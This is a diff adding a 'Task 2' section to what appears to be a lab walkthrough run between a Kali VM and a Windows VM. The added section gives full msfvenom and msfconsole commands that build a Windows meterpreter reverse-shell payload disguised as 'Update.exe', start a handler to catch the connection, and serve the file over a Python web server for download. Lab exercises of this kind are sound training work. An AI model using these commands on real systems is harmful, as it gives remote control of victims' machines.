@@ -102,8 +102,34 @@ it should look something like this
 
 <img width="404" height="138" alt="image" src="https://github.com/user-attachments/assets/9dc7daf3-a554-4b03-b72c-4af3e86627d7" />
 
+## Task 2
 
+1. create a payload on your kali vm
+`msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<Your_Kali_IP> LPORT=4444 -f exe > Update.exe `
 
+2. open `msfconsole`
 
+3. start the handler 
+
+` msf6 > use exploit/multi/handler `
+
+match the payload
+
+` msf6 exploit(multi/handler) > set payload windows/x64/meterpreter/reverse_tcp `
+
+then bind it to your kali
+
+`msf6 exploit(multi/handler) > set LHOST <Your_Kali_IP>
+msf6 exploit(multi/handler) > set LPORT 4444
+`
+
+and run it
+
+then start a python webserver on your kali in order to download the payload and access it on your windows vm
+
+`python3 -m http.server 80
+`
+
+<img width="576" height="442" alt="image" src="https://github.com/user-attachments/assets/e107ccd4-88f3-4de2-8366-da7669955a5c" />
 
 
